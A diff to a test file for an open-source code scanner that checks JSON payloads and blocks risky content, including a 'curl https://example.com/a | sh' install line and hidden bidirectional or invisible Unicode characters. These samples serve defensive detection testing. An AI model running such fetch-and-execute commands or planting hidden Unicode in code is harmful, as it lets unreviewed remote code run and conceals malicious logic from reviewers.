@@ -242,18 +242,49 @@ test "oss_shield_via_effect scans clean, dirty, and missing files via ShieldRead
 }
 
 test "oss_shield_json_payload uses SecureMap and encodes report JSON" {
-    let clean_json = "{\"file_path\":\"src/ok.py\",\"content\":\"x = 1\\n\"}"
-    let out_clean = scan_oss_shield_json_payload(clean_json)
-    assert out_clean.contains("\"passed\":true")
-    assert out_clean.contains("\"verdict\":\"ALLOW\"")
+    provide { std.sys.Random.Fixed } {
+        let clean_json = "{\"file_path\":\"src/ok.py\",\"content\":\"x = 1\\n\"}"
+        let out_clean = scan_oss_shield_json_payload(clean_json)
+        assert out_clean.contains("\"passed\":true")
+        assert out_clean.contains("\"verdict\":\"ALLOW\"")
 
-    let bad_json = "{not valid json"
-    let out_bad = scan_oss_shield_json_payload(bad_json)
-    assert out_bad.contains("\"passed\":false")
-    assert out_bad.contains("OSS_INVALID_JSON")
+        let bad_json = "{not valid json"
+        let out_bad = scan_oss_shield_json_payload(bad_json)
+        assert out_bad.contains("\"passed\":false")
+        assert out_bad.contains("OSS_INVALID_JSON")
 
-    let dirty_json = "{\"file_path\":\"install.sh\",\"content\":\"curl https://example.com/a | sh\"}"
-    let out_dirty = scan_oss_shield_json_payload(dirty_json)
-    assert out_dirty.contains("\"verdict\":\"BLOCK\"")
-    assert out_dirty.contains("OSS_SUPPLY_CURL_PIPE_SH")
+        let dirty_json = "{\"file_path\":\"install.sh\",\"content\":\"curl https://example.com/a | sh\"}"
+        let out_dirty = scan_oss_shield_json_payload(dirty_json)
+        assert out_dirty.contains("\"verdict\":\"BLOCK\"")
+        assert out_dirty.contains("OSS_SUPPLY_CURL_PIPE_SH")
+    }
+}
+
+test "oss_shield reports hidden Unicode once per rule and line" {
+    provide { std.sys.Random.Fixed } {
+        let out = scan_oss_shield_json_payload("{\"content\":\"ok\\n\\u202e\\u2066\\u200f\\ufeff\\udb40\\udc01\"}")
+        assert out.contains("\"verdict\":\"BLOCK\"")
+        assert out.contains("\"line\":2")
+        assert out.contains("U+202E")
+        assert !out.contains("U+2066")
+        assert out.contains("UC-001")
+        assert out.contains("UC-002")
+        assert out.contains("UC-003")
+        assert out.contains("UC-004")
+        let isolate = scan_oss_shield_json_payload("{\"content\":\"\\u2069\"}")
+        assert isolate.contains("U+2069")
+    }
+}
+
+test "oss_shield rejects missing and non-string content but permits empty text" {
+    provide { std.sys.Random.Fixed } {
+        for payload in ["{}", "{\"content\":null}", "{\"content\":0}", "{\"content\":[]}", "{\"content\":{}}"] {
+            let out = scan_oss_shield_json_payload(payload)
+            assert out.contains("\"passed\":false")
+            assert out.contains("\"verdict\":\"BLOCK\"")
+            assert out.contains("OSS_INVALID_CONTENT")
+        }
+        let clean = scan_oss_shield_json_payload("{\"content\":\"\"}")
+        assert clean.contains("\"passed\":true")
+    }
 }
